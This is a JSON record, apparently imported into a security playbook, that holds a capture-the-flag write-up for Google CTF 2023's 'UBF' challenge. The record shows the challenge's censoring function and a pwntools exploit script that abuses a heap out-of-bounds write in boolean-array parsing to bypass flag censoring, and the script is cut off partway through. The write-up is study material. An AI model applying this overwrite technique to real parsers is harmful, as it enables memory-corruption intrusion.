@@ -1,0 +1,175 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "challenge",
+  "search_visibility": "evidence",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "challenge",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {
+    "event": "Google Capture The Flag 2023",
+    "task": "UBF",
+    "tags": [],
+    "team": "KITCTF",
+    "original_url": "http://ubf.2023.ctfcompetition.com"
+  },
+  "quality_flags": [
+    "ctftime_import",
+    "full_text",
+    "untrusted_external_content"
+  ],
+  "id": "ctftime-2023-38919",
+  "technique_id": "TECH-415D74ADBCA0C41F",
+  "name": "UBF — Google Capture The Flag 2023",
+  "category": "misc",
+  "schema_category": "misc",
+  "subcategory": "general",
+  "platform": "",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [],
+  "description": "UBF For the full experience with images see the original blog post! TL;DR: the challenge is a UBF parser with an out of bounds write vulnerability in boolean arrays because of missing header checks. This vulnerability allows us to overwrite string data and get the uncensored flag. The provided binary is an unpacking utility for a custom binary data format. It accepts a blob of base64-encoded data, tries to interpret this data as its custom format and unpack it and then prints the unpacked data o",
+  "concept": "UBF For the full experience with images see the original blog post! TL;DR: the challenge is a UBF parser with an out of bounds write vulnerability in boolean arrays because of missing header checks. This vulnerability allows us to overwrite string data and get the uncensored flag. The provided binary is an unpacking utility for a custom binary data format. It accepts a blob of base64-encoded data, tries to interpret this data as its custom format and unpack it and then prints the unpacked data o",
+  "objective": "UBF For the full experience with images see the original blog post! TL;DR: the challenge is a UBF parser with an out of bounds write vulnerability in boolean arrays because of missing header checks. This vulnerability allows us to overwrite string data and get the uncensored flag. The provided binary is an unpacking utility for a custom binary data format. It accepts a blob of base64-encoded data, tries to interpret this data as its custom format and unpack it and then prints the unpacked data o",
+  "prerequisites": [],
+  "indicators": [],
+  "flag_method": {
+    "location": "Writeup",
+    "format": "event-specific"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "ctftime/2023",
+    "url": "https://ctftime.org/writeup/38919",
+    "author": "KITCTF",
+    "license": "respective authors",
+    "path": "writeup/38919",
+    "retrieved_at": "2026-11-29T00:00:00+00:00",
+    "content_sha256": "d0447cde7a71f0571dec62f8b8843a07e04c2800a11c8cdda3a2dd6ee62b833a",
+    "usage_note": "Imported from CTFtime for local study; original writeup remains under its author terms.",
+    "source_urls": [
+      "https://ctftime.org/writeup/38919",
+      "http://ubf.2023.ctfcompetition.com",
+      "https://ik0ri4n.de/google-ctf-23/#ubf"
+    ]
+  },
+  "source_urls": [
+    "https://ctftime.org/writeup/38919",
+    "http://ubf.2023.ctfcompetition.com",
+    "https://ik0ri4n.de/google-ctf-23/#ubf"
+  ],
+  "source_repository": "ctftime/2023",
+  "author": "KITCTF",
+  "license": "respective authors",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Imported from CTFtime; not independently executed.",
+    "evidence": "",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-11-29T00:00:00+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Imported from CTFtime; tags are author-supplied and the writeup was not independently reproduced.",
+  "when": {
+    "signals": [
+      "UBF",
+      "Google Capture The Flag 2023"
+    ],
+    "services": [],
+    "os": "",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "step-1",
+      "order": 1,
+      "phase": "analysis",
+      "title": "UBF",
+      "action": "*For the full experience with images see the original blog post!*\n\n**TL;DR:** the challenge is a UBF parser with an out of bounds write vulnerability in boolean arrays because of missing header checks. This vulnerability allows us to overwrite string data and get the uncensored flag.\n\nThe provided binary is an unpacking utility for a custom binary data format. It accepts a blob of base64-encoded data, tries to interpret this data as its custom format and unpack it and then prints the unpacked data or an error message as a result.\n\nThe binary format contains at least one block of data, so called entries, that must contain a header of a certain length and structure and data depending on its type. UBF supports three data types: - **String arrays:** contain a short array of lengths and then the raw string data - Support environment variable expansion via `$NAME` - Flag strings are later censored before printing - **Int arrays:** contain raw integer bytes as data - **Boolean arrays:** contain raw boolean bytes as data\n\nNow, the header contains a bunch of type and size information, some of them redundant: - The initial size of the data buffer for the parsed entry - The type byte, `'s'` for strings, `'i'` for integers and `'b'` for booleans - The number of array entries - The raw length of the data\n\nNow, there are a few relevant checks, especially for string arrays, to avoid data corruption: - The raw length must be the size of the raw data entry (the shorts containing the length for string arrays) multiplied with the number of array entries. - The initial size of the entry buffer must fit at least the raw length. -The copied data may not exceed the input data\n\nAll these checks seem to be correctly implemented for string arrays but integer arrays and boolean arrays simply ignore the specified raw length. Now, @ju256 (with whom I worked on this challenge) noted the suspiciously named method `fix_corrupt_booleans()`. This method converts up to the number of entries of bytes to real booleans after the copied data while respecting the initial size of the data buffer. Now, this method may fix the boolean data that was copied, but only if the specified raw length is zero. Since this value is never checked though and the only bounds check on this fix is an upper bounds check we can use negative values to abuse this out of bounds (OOB) heap write vulnerability.\n\n```c void censor_string(char *input,int length) { if ((((5 < length) && (*input == 'C')) && (input[1] == 'T')) && ((input[2] == 'F' && (input[3] == '{')))) { memset(input + 4,L'X',(long)(length + -5)); } return; } ```\n\nOur ultimate goal for this challenge is to use variable expansion to get the flag string and somehow avoid it being censored. Because of the check in the `censor_string()` function we can do so by first sending a string array and then a boolean array and using the vulnerability we found to change one of the `'<REDACTED_FLAG>'`-bytes to `0x01`. Even better, we can overwrite the length short at the start of the data buffer with `0x01` which disables the check in this method and still gives us the whole string because it is printed with `snprintf()` and `%s` ignoring the supposed length. To consistently place the two allocated heap blocks for the entries at a fixed offset from each other on the stack we can set the same initial buffer size. This is because heap allocation strategies typically place blocks of the same size together to utilize memory space as best as possible. See the memory dump below to understand the offset:\n\nMemory dump of entry structures in fix_corrupt_booleans()\n\nThe final solution simply builds such a payload with a working offset and sends the base64-encoded data:\n\n```py import pwn import base64\n\ndef example_str(): data = b\"\"\n\nwords = [b\"Example\", b\"$FLAG\", b\"$MOTD\", b\"$TEAM\"]\n\ndata += pwn.p32(len(words)*2) # initial length data += b's' # type data += pwn.p16(len(words)) # blocks data += pwn.p16(len(words)*2) # raw length of blocks\n\nfor w in words: data += pwn.p16(len(w)) for w in words: data += w\n\nprint(data) return data\n\ndef example_bool(): data = b\"\"\n\nbools = [True, False]\n\ndata += pwn.p32(len(bools)) # initial length data += b'b' # type data += pwn.p16(len(bools)) # blocks data += pwn.p16(5 & 0xffff) # raw length of blocks\n\nfor b in bools: data += b\"\\\\01\" if b else b\"\\\\00\"\n\nprint(data) return data\n\ndef payload(): data = b\"\"\n\nwords = [b\"$FLAG\"]\n\ndata += pwn.p32(0x200) # initial length data += b's' # type data += pwn.p16(len(words)) # blocks data += pwn.p16(len(words)*2) # raw length of blocks\n\nfor w in words: data += pwn.p16(len(w)) for w in words: data += w\n\nbools = [True]\n\ndata += pwn.p32(0x200) # initial length data += b'b' # type data += pwn.p16(len(bools)) # blocks data += pwn.p16((-0x240) & 0xffff) # offset to overwrite length, use -0x23e to overwrite the first 'C'\n\nfor b in bools: data += b\"\\\\01\" if b else b\"\\\\00\" return data\n\nwith pwn.remote(\"[ubf.2023.ctfcompetition.com](http://ubf.2023.ctfcompetition.com)\", 1337) as conn: data",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "step-1",
+      "order": 1,
+      "phase": "analysis",
+      "title": "UBF",
+      "action": "*For the full experience with images see the original blog post!*\n\n**TL;DR:** the challenge is a UBF parser with an out of bounds write vulnerability in boolean arrays because of missing header checks. This vulnerability allows us to overwrite string data and get the uncensored flag.\n\nThe provided binary is an unpacking utility for a custom binary data format. It accepts a blob of base64-encoded data, tries to interpret this data as its custom format and unpack it and then prints the unpacked data or an error message as a result.\n\nThe binary format contains at least one block of data, so called entries, that must contain a header of a certain length and structure and data depending on its type. UBF supports three data types: - **String arrays:** contain a short array of lengths and then the raw string data - Support environment variable expansion via `$NAME` - Flag strings are later censored before printing - **Int arrays:** contain raw integer bytes as data - **Boolean arrays:** contain raw boolean bytes as data\n\nNow, the header contains a bunch of type and size information, some of them redundant: - The initial size of the data buffer for the parsed entry - The type byte, `'s'` for strings, `'i'` for integers and `'b'` for booleans - The number of array entries - The raw length of the data\n\nNow, there are a few relevant checks, especially for string arrays, to avoid data corruption: - The raw length must be the size of the raw data entry (the shorts containing the length for string arrays) multiplied with the number of array entries. - The initial size of the entry buffer must fit at least the raw length. -The copied data may not exceed the input data\n\nAll these checks seem to be correctly implemented for string arrays but integer arrays and boolean arrays simply ignore the specified raw length. Now, @ju256 (with whom I worked on this challenge) noted the suspiciously named method `fix_corrupt_booleans()`. This method converts up to the number of entries of bytes to real booleans after the copied data while respecting the initial size of the data buffer. Now, this method may fix the boolean data that was copied, but only if the specified raw length is zero. Since this value is never checked though and the only bounds check on this fix is an upper bounds check we can use negative values to abuse this out of bounds (OOB) heap write vulnerability.\n\n```c void censor_string(char *input,int length) { if ((((5 < length) && (*input == 'C')) && (input[1] == 'T')) && ((input[2] == 'F' && (input[3] == '{')))) { memset(input + 4,L'X',(long)(length + -5)); } return; } ```\n\nOur ultimate goal for this challenge is to use variable expansion to get the flag string and somehow avoid it being censored. Because of the check in the `censor_string()` function we can do so by first sending a string array and then a boolean array and using the vulnerability we found to change one of the `'<REDACTED_FLAG>'`-bytes to `0x01`. Even better, we can overwrite the length short at the start of the data buffer with `0x01` which disables the check in this method and still gives us the whole string because it is printed with `snprintf()` and `%s` ignoring the supposed length. To consistently place the two allocated heap blocks for the entries at a fixed offset from each other on the stack we can set the same initial buffer size. This is because heap allocation strategies typically place blocks of the same size together to utilize memory space as best as possible. See the memory dump below to understand the offset:\n\nMemory dump of entry structures in fix_corrupt_booleans()\n\nThe final solution simply builds such a payload with a working offset and sends the base64-encoded data:\n\n```py import pwn import base64\n\ndef example_str(): data = b\"\"\n\nwords = [b\"Example\", b\"$FLAG\", b\"$MOTD\", b\"$TEAM\"]\n\ndata += pwn.p32(len(words)*2) # initial length data += b's' # type data += pwn.p16(len(words)) # blocks data += pwn.p16(len(words)*2) # raw length of blocks\n\nfor w in words: data += pwn.p16(len(w)) for w in words: data += w\n\nprint(data) return data\n\ndef example_bool(): data = b\"\"\n\nbools = [True, False]\n\ndata += pwn.p32(len(bools)) # initial length data += b'b' # type data += pwn.p16(len(bools)) # blocks data += pwn.p16(5 & 0xffff) # raw length of blocks\n\nfor b in bools: data += b\"\\\\01\" if b else b\"\\\\00\"\n\nprint(data) return data\n\ndef payload(): data = b\"\"\n\nwords = [b\"$FLAG\"]\n\ndata += pwn.p32(0x200) # initial length data += b's' # type data += pwn.p16(len(words)) # blocks data += pwn.p16(len(words)*2) # raw length of blocks\n\nfor w in words: data += pwn.p16(len(w)) for w in words: data += w\n\nbools = [True]\n\ndata += pwn.p32(0x200) # initial length data += b'b' # type data += pwn.p16(len(bools)) # blocks data += pwn.p16((-0x240) & 0xffff) # offset to overwrite length, use -0x23e to overwrite the first 'C'\n\nfor b in bools: data += b\"\\\\01\" if b else b\"\\\\00\" return data\n\nwith pwn.remote(\"[ubf.2023.ctfcompetition.com](http://ubf.2023.ctfcompetition.com)\", 1337) as conn: data",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [
+    {
+      "kind": "source_import",
+      "source_url": "https://ctftime.org/writeup/38919",
+      "name": "UBF",
+      "validation_status": "imported",
+      "action": "review_source_import",
+      "at": "2026-11-29T00:00:00+00:00",
+      "note": "CTFtime 2023 writeup imported; tags and content need review before promotion."
+    }
+  ],
+  "created_at": "2026-11-29T09:37:01.306659+00:00",
+  "updated_at": "2026-11-29T12:11:25+00:00"
+}
